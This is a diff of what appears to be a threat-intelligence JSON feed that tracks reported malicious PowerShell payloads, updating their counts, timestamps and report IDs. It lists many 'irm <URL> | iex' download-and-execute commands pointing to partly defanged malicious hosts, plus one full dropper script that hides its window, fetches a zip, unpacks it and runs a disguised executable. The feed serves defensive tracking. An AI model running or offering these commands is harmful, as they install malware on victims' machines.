@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "(irm '<URL>')|iex",
-    "DistinctPayloadCount": 67,
-    "ReportCount": 67,
+    "DistinctPayloadCount": 70,
+    "ReportCount": 70,
     "FirstSeen": "2026-11-22T10:02:50.046000+00:00",
-    "LastSeen": "2026-11-29T01:30:18.367000+00:00",
+    "LastSeen": "2026-11-29T01:55:18.434000+00:00",
     "ReportIds": [
       "cmwro4vsm2qpw0omlz9qmz51u",
       "cmwrpci4a2rj30omlkcmoos2p",
@@ -72,7 +72,10 @@
       "cmx155wdm06fw0omlpswl4hxg",
       "cmx15f16306wf0omlu1dcobgr",
       "cmx15twvq07bu0oml98wvgtbt",
-      "cmx15wqgc07ej0oml78gl6ut7"
+      "cmx15wqgc07ej0oml78gl6ut7",
+      "cmx16dgt607rn0oml2o5stbnj",
+      "cmx16m8dj07yr0oml6lgin9tj",
+      "cmx16svtr085u0oml5c7jy43x"
     ],
     "PayloadExamples": [
       "(irm 'https://cfverification[.]com/8pchkbdes5/0092e398076894fb')|iex",
@@ -95,10 +98,13 @@
       "(irm 'https://cfverification[.]com/8pchkbdes5/abaa0e2b9cbc0f2d')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/acd66c0ba8813f0c')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/b2894c9543046b52')|iex",
+      "(irm 'https://cfverification[.]com/8pchkbdes5/b84bf0ded7b74961')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/c947372db44edb96')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/d1b4f0eade2f727b')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/e6dac4810b0a472b')|iex",
+      "(irm 'https://cfverification[.]com/8pchkbdes5/ea5c0385f9b4bfbd')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/f75eca5493d7a200')|iex",
+      "(irm 'https://cfverification[.]com/8pchkbdes5/fd4210dc0b4e0cfe')|iex",
       "(irm 'https://cfverification[.]com/ben/5090c6de66164869')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/023cf003bfe9c9b9')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/05b20b325b2ab321')|iex",
@@ -146,10 +152,10 @@
   },
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 64,
-    "ReportCount": 64,
+    "DistinctPayloadCount": 66,
+    "ReportCount": 66,
     "FirstSeen": "2026-11-22T03:29:06.177000+00:00",
-    "LastSeen": "2026-11-29T01:16:02.434000+00:00",
+    "LastSeen": "2026-11-29T01:44:47.022000+00:00",
     "ReportIds": [
       "cmwra2jib2ga20oml2najpclq",
       "cmwrgnlfo2k4c0omlo06v7ukp",
@@ -214,7 +220,9 @@
       "cmx15aq6406od0oml65iiwk04",
       "cmx15bbe506qw0omle9y45z0x",
       "cmx15dgjm06th0oml2be31o05",
-      "cmx15edwy06uk0omlzgvs1qs3"
+      "cmx15edwy06uk0omlzgvs1qs3",
+      "cmx16efao07uh0omlw68l844c",
+      "cmx16fcld07vb0omly2f84v8a"
     ],
     "PayloadExamples": [
       "irm 'browse-login[.]info/083af9e16202853f'|iex;",
@@ -243,9 +251,11 @@
       "irm 'codes-veri.beer/84b20b969552e5ec'|iex;",
       "irm 'codes-veri.beer/86f660a3b7d0fcb9'|iex;",
       "irm 'codes-veri.beer/8a9b3e727c9a4d36'|iex;",
+      "irm 'codes-veri.beer/98006ed3e2365a34'|iex;",
       "irm 'codes-veri.beer/9e9b33ba9d5e4e91'|iex;",
       "irm 'codes-veri.beer/a316687d96e38625'|iex;",
       "irm 'codes-veri.beer/a4762c31263a8b4d'|iex;",
+      "irm 'codes-veri.beer/a6c4330e632282a1'|iex;",
       "irm 'codes-veri.beer/b0d21e478c58debc'|iex;",
       "irm 'codes-veri.beer/b605fc9221f5dda1'|iex;",
       "irm 'codes-veri.beer/bee93eae5f14eb1b'|iex;",
@@ -317,9 +327,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 6,
-    "ReportCount": 34,
+    "ReportCount": 35,
     "FirstSeen": "2026-11-22T04:08:39.055000+00:00",
-    "LastSeen": "2026-11-29T01:27:17.732000+00:00",
+    "LastSeen": "2026-11-29T01:33:11.123000+00:00",
     "ReportIds": [
       "cmwrbhefp2hzv0omlbe37fsqt",
       "cmwrd2dg22ir70omlf543udnz",
@@ -354,7 +364,8 @@
       "cmwz2jbcw0ief0omlg3kvw0zx",
       "cmx0tib7n00rc0omlp5klvgr1",
       "cmx13uv4u05x00oml78lwjpnx",
-      "cmx15suy107ba0omlmz9wna8e"
+      "cmx15suy107ba0omlmz9wna8e",
+      "cmx160fmt07j90omluhbkge0a"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/be1c-3b11c244d2b2/bc99-45b9-a035-f6af7c134dd7/-/raw/main/7F5-4410-9a93-F371ffdFaF84 | IEX",
@@ -489,11 +500,10 @@
   {
     "Pattern": "$url = \"<URL>\";\n$filename = \"Boost Note.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"TlkVMerN.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 10,
-    "FirstSeen": "2026-11-22T02:22:56.866000+00:00",
+    "ReportCount": 9,
+    "FirstSeen": "2026-11-22T03:31:15.014000+00:00",
     "LastSeen": "2026-11-22T10:45:15.619000+00:00",
     "ReportIds": [
-      "cmwr7pgt22e9o0omlvwxnrtf0",
       "cmwra5awt2gdb0oml2wrx9ac8",
       "cmwrab7xy2goc0omljjalxr0i",
       "cmwrafsk02grn0oml54yr36kr",
